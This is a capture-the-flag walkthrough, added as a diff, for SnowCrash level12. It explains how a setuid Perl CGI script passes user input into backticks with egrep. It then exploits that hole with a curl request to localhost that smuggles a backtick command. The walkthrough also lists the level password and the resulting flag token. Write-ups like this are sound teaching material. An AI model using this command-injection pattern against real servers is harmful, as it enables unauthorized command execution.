@@ -1,0 +1,59 @@
+#log with SSH on localhost or IP shown on network
+ssh level12@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level12
+password : fa6v5ateaw21peobuub8ipe6s
+
+#Find password then login on flagXX and getflag
+su flag12
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+level12@SnowCrash:~$ users
+level09 level12
+
+level12@SnowCrash:~$ groups
+level12 users
+
+level12@SnowCrash:~$ ls -l
+total 4
+-rwsr-sr-x+ 1 flag12 level12 464 Mar  5  2016 level12.pl
+
+#We have a perl script with exe flag12 rights
+level12@SnowCrash:~$ cat level12.pl
+-- We notice several key points:
+The script hosts a server on localhost:4646 and uses CGI.
+The function t uses regular expressions and backticks.
+
+Backticks: In Perl, backticks execute a command similar to the execute() function.
+The content within the backticks is executed before the Perl script continues.
+
+#Understand the Vulnerability
+The variable xx in the script is processed using regular expressions to filter through two different patterns.
+After that, the variable is used within backticks with egrep.
+	@output = `egrep "^$xx" /tmp/xd 2>&1`;
+
+egrep: This command interprets patterns as extended regular expressions, equivalent to grep -E.
+Therefore, xx is used in a regular expression and we can exploit this with backticks to execute a command on our virtual machine.
+
+#Create an Executable Script
+To exploit the vulnerability, we create an executable script in /var/tmp that contains the getflag command.
+
+#Create the Script:
+level12@SnowCrash:~$ echo 'getflag | wall' > /tmp/SCRIPT
+level12@SnowCrash:~$ cat /tmp/SCRIPT
+getflag | wall
+
+#Make the Script Executable:
+level12@SnowCrash:~$ chmod +x /tmp/SCRIPT
+
+#Access the Server and Execute the Exploit with local host
+level12@SnowCrash:~$ curl localhost:4646?x='`/*/SCRIPT`'
+
+Broadcast Message from flag12@Snow
+        (somewhere) at 13:07 ...
+
+Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
